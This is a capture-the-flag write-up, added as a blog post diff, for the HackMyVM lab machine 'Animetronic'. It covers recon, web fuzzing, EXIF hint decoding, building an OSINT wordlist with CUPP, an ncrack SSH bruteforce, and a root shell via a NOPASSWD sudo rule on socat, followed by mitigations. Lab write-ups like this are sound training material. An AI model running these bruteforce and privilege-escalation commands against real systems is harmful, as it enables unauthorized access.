@@ -1,0 +1,212 @@
+---
+title: "Animetronic"
+description: "HackMyVM machine solved through OSINT-built wordlists, SSH credential bruteforcing, and a NOPASSWD sudo rule on socat."
+pubDate: "2026-12-03"
+heroImage: "../../../assets/images/hackmyvm/animetronic.png"
+platform: "hackmyvm"
+difficulty: "easy"
+os: "linux"
+---
+
+## Overview
+
+Animetronic is an easy Linux machine from HackMyVM. There is no software vulnerability to exploit here: the whole machine is about following a trail of hints left on the website, turning them into a targeted wordlist, and using that wordlist where it matters.
+
+| | |
+|---|---|
+| **Platform** | HackMyVM |
+| **OS** | Linux |
+| **Difficulty** | Easy |
+| **Target** | `10.0.2.9` (my lab network) |
+
+**Attack path**
+
+1. Discover the host and scan it. SSH and a web server with the machine's name as its title.
+2. Fuzz the website and find a staff area with an image and a personal-information file.
+3. The image's EXIF metadata hides a message, encoded so that it only reads correctly once un-flipped, pointing to a hidden page.
+4. That page says a user's password is built from the personal information found earlier. We turn that information into a wordlist and bruteforce SSH with it. Initial access.
+5. A note in another user's home directory, also encoded, names a file containing their password. Lateral movement.
+6. That user can run `socat` as root through `sudo`, which gives a root shell.
+
+## Reconnaissance
+
+As always, we start with a ping sweep to find the host:
+
+```bash
+fping -ag 10.0.2.0/24 2> /dev/null
+```
+
+The target is:
+
+```text
+10.0.2.9
+```
+
+A default Nmap scan with its standard scripts is usually enough to see what we are dealing with:
+
+```bash
+nmap -sC 10.0.2.9
+```
+
+Both ports we need are already in the top 1000, so there is no reason to scan further this time:
+
+- **22/tcp:** SSH, OpenSSH 8.9p1 on Ubuntu.
+- **80/tcp:** HTTP, Apache 2.4.52, page titled `Animetronic`.
+
+## Web Enumeration
+
+The home page itself has nothing obvious on it, so we fuzz for directories:
+
+```bash
+ffuf -u http://10.0.2.9/FUZZ \
+-w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt
+```
+
+This turns up `/staffpages`. We fuzz it the same way:
+
+```bash
+ffuf -u http://10.0.2.9/staffpages/FUZZ \
+-w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt
+```
+
+Two files show up: `new_employees.jpg` and `personal_info.txt`.
+
+### Hidden message in the image
+
+A JPEG is a reasonable place to hide something in its metadata, so we check it with Exiftool:
+
+```bash
+exiftool new_employees.jpg
+```
+
+The `Comment` field holds a short label and a base64 string:
+
+```text
+page for you michael : ya/HnXNzyZDGg8ed4oC+yZ9vybnigL7Jr8SxyZTJpcmQx53Xnwo=
+```
+
+Decoding it does not give plain text directly:
+
+```bash
+echo "ya/HnXNzyZDGg8ed4oC+yZ9vybnigL7Jr8SxyZTJpcmQx53Xnwo=" | base64 -d
+```
+
+```text
+ɯǝssɐƃǝ‾ɟoɹ‾ɯıɔɥɐǝן
+```
+
+That is readable text written with "flipped" Unicode look-alike characters, the kind used to make upside-down text (`ɐ` for `a`, `ǝ` for `e`, `ɹ` for `r`, and so on, with `‾` standing in for an underscore). Reading each glyph as its normal letter gives:
+
+```text
+message_for_michael
+```
+
+That is a page on the site, `/staffpages/message_for_michael`, written as if from the company to `michael`: it says his password is easy to guess, because it is built from the personal information in `personal_info.txt`, the other file the fuzzing found.
+
+### Building a wordlist from personal_info.txt
+
+We fetch that file directly:
+
+```bash
+curl http://10.0.2.9/staffpages/personal_info.txt
+```
+
+It lists michael's full name, birth date (`19/10/1996`), his children's names, and a hobby (swimming). That is exactly the kind of input a targeted password-guessing tool wants, so we feed it into CUPP:
+
+```bash
+sudo cupp -i
+```
+
+CUPP asks a series of questions interactively. We answer with what we found, leaving fields blank when we do not have that information:
+
+```text
+First Name: michael
+Birthdate (DDMMYYYY): 19101996
+Add some key words about the victim? Y/[N]: y
+Keywords: swimming,ahmed,yasser,adam
+```
+
+It generates `michael.txt`, a wordlist built entirely from the personal details the website leaked.
+
+## Initial Access
+
+With a targeted wordlist instead of a generic one, we run an online bruteforce against SSH:
+
+```bash
+ncrack -v --user michael -P michael.txt 10.0.2.9:22
+```
+
+Ncrack finds a valid password for `michael` in that list. The underlying issue is that the password is a predictable transformation of public personal data, so a wordlist built from exactly that data cracks it. We log in with it and read the user flag.
+
+## Lateral Movement
+
+Once logged in as `michael`, we look at what other users have on the system. `henry`'s home directory has a readable note:
+
+```bash
+cat /home/henry/Note.txt
+```
+
+It contains another base64 string. This time it decodes directly, no un-flipping needed:
+
+```bash
+echo "aGVucnlwYXNzd29yZC50eHQK" | base64 -d
+```
+
+```text
+henrypassword.txt
+```
+
+That is a filename, not a path, and it is not in any obvious location, so we search the whole filesystem for it:
+
+```bash
+find / -name henrypassword.txt 2>/dev/null
+```
+
+It turns up buried a few directories deep under `henry`'s home. Reading it gives `henry`'s password, which we use to log in over SSH:
+
+```bash
+ssh henry@10.0.2.9
+```
+
+## Privilege Escalation
+
+As with any new user, the first check is what they can run as root:
+
+```bash
+sudo -l
+```
+
+The output allows:
+
+```text
+(root) NOPASSWD: /usr/bin/socat
+```
+
+Socat is a networking Swiss-army knife: among many other things, it can connect one data stream to a running process. Pointing one side at our own terminal (`stdin`) and the other at `exec:/bin/bash`, and running the whole thing through `sudo`, gives a shell that `bash` was started as: root.
+
+```bash
+sudo socat stdin exec:/bin/bash
+```
+
+```bash
+whoami
+```
+
+```text
+root
+```
+
+With a shell as root, we can read `/root/root.txt`.
+
+## Mitigations
+
+- **No secrets on the public website:** personal information, even seemingly harmless details like a birth date or a hobby, should never be reachable by an unauthenticated user. It is exactly what password-guessing tools are built to use.
+- **Passwords must not be derived from public or guessable data.** A password built from a name and a birth date is no stronger than publishing the password itself.
+- **Audit `sudo` rules regularly.** `socat`, like many networking and scripting tools, can spawn an arbitrary shell. A `NOPASSWD` rule on it is equivalent to full root access for that user.
+
+## Lessons learned
+
+- **OSINT applies to machines, not just people:** metadata, hidden pages, and "staff" files are often placed deliberately. Treat every file the web server serves as a potential clue, not just the ones that look technical.
+- **Encoding is not encryption:** base64 and character-substitution tricks like flipped Unicode text only slow down a human reader; they do not protect anything from an automated or determined attacker.
+- **Build wordlists from what the target actually leaks.** A small, targeted wordlist built from real personal data succeeds where a generic one would take far longer, or fail outright.
+- **`sudo -l` is still the first move after getting any shell.** GTFOBins-style binaries like `socat` turn a narrow permission into full root.
